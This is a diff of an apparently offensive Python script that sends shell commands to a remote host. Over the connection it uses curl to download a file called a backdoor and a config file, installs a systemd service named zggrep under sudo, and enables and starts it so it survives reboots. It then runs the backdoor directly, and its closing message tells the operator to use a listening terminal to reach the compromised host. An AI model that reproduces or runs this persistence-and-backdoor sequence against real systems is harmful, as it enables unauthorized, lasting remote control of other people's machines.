@@ -43,39 +43,32 @@ try:
     shell.send((f"curl -o zggrep.py {backdoor_link}").encode())
     print("Downloading backdoor...")
     time.sleep(1)
-    output = ""
-    while shell.recv_ready():
-        output += shell.recv(4096).decode("utf-8")     
-    print(output)
     
     # get config
     config_link = f"{repo_path}/main/config.py\n"
     shell.send((f"curl -O {config_link}").encode())
     print("Downloading config file...")
     time.sleep(1)
-    output = ""
-    while shell.recv_ready():
-        output += shell.recv(4096).decode("utf-8")     
-    print(output)   
     
     service_link = f"{repo_path}/main/persist.service\n"
     shell.send((f"sudo curl -fsSL -o /etc/systemd/system/zggrep.service {service_link}").encode())
-    print("Downloading service job file...")
+    print("Downloading service job...")
     time.sleep(1)
-    output = ""
-    while shell.recv_ready():
-        output += shell.recv(4096).decode("utf-8")     
-    print(output)
     
     # add client connection to run on boot
     shell.send(b"sudo systemctl daemon-reload\n")
     shell.send(b"sudo systemctl enable zggrep.service\n")
     
+    time.sleep(2)
     # run payload
     shell.send(b"sudo systemctl start zggrep.service\n")
     shell.send(b"journalctl -u zggrep --no-pager\n")
     
+    time.sleep(1)
+    shell.send(b"python /bin/zggrep.py")
+    
     print("Payload has run, use the listening terminal to access host. Ending start script.")
+    time.sleep(10)
     
 finally:
     # close the connection
